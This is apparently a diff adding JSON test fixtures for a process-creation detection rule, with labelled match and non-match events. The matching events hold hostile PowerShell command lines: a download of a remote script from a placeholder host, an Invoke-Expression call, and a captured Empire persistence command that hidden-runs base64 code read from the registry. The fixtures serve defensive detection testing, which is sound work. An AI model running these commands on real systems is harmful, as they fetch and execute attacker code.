@@ -1,0 +1,43 @@
+[
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "EventID": 1,
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell -c \"(New-Object Net.WebClient).DownloadString('https://files.example/a.ps1')\"",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+    }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "EventID": 1,
+      "Image": "C:\\Windows\\System32\\cmd.exe",
+      "CommandLine": "cmd /c powershell Invoke-Expression $a",
+      "ParentImage": "C:\\Windows\\explorer.exe"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "EventID": 1,
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell Get-ChildItem C:\\Temp",
+      "ParentImage": "C:\\Windows\\explorer.exe"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "EventID": 1,
+      "Image": "C:\\Windows\\System32\\notepad.exe",
+      "CommandLine": "notepad C:\\notes\\Invoke-Build.txt",
+      "ParentImage": "C:\\Windows\\explorer.exe"
+    }
+  },
+  {"expect_match": true, "origin": "capture", "origin_ref": "https://github.com/OTRF/Security-Datasets/blob/master/datasets/atomic/windows/persistence/host/empire_schtasks_creation_execution_elevated_user.zip (Security event 4688; NewProcessName and ParentProcessName are written as Image and ParentImage)", "event": {"Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "CommandLine": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NonI -W hidden -c \"IEX ([Text.Encoding]::UNICODE.GetString([Convert]::FromBase64String((gp HKLM:\\Software\\Microsoft\\Network debug).debug)))\"", "ParentImage": "C:\\Windows\\System32\\svchost.exe"}}
+]
